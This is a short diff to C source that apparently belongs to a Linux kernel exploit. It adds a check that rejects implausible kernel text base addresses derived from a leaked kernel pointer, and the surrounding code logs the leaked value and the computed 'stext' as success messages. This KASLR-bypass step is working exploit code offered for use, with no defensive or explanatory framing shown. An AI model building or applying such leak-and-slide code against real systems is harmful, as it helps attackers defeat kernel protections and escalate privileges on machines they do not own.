@@ -32,6 +32,15 @@ static atomic_int slide_consume_sched_ok;
 static atomic_int slide_consume_last_sched_ret;
 static atomic_int slide_consume_last_sched_errno;
 
+/* The leak is derived from a kernel pointer, so a direct-map pointer can look
+ * canonical while still producing a bogus text base.  Keep only candidates in
+ * the same top-level VA region as the configured kernel image base. */
+static int slide_base_valid(uint64_t stext) {
+  const uint64_t region_mask = 0xffff000000000000ULL;
+  return stext >= KIMAGE_TEXT_BASE &&
+         (stext & region_mask) == (KIMAGE_TEXT_BASE & region_mask);
+}
+
 int slide_pselect_words_per_set(void) {
   int bits_per_word = (int)(8 * sizeof(unsigned long));
   return (SLIDE_PSELECT_NFDS + bits_per_word - 1) / bits_per_word;
@@ -386,6 +395,11 @@ uint64_t slide_read_stext(void) {
 
   uint64_t off = p0_alias_image_offset(SLIDE_NFULNL_LOGGER);
   uint64_t stext = leaked - off;
+  if (!slide_base_valid(stext)) {
+    pr_warning("slide rejected text base=%016llx (outside KIMAGE region)\n",
+               (unsigned long long)stext);
+    return 0;
+  }
   pr_success("slide boot_id_leaked_nfulnl_logger pid=%d value=%016llx stext=%016llx\n",
              getpid(), (unsigned long long)leaked, (unsigned long long)stext);
   pr_success("slide boot_id-derived_stext pid=%d value=%016llx\n",
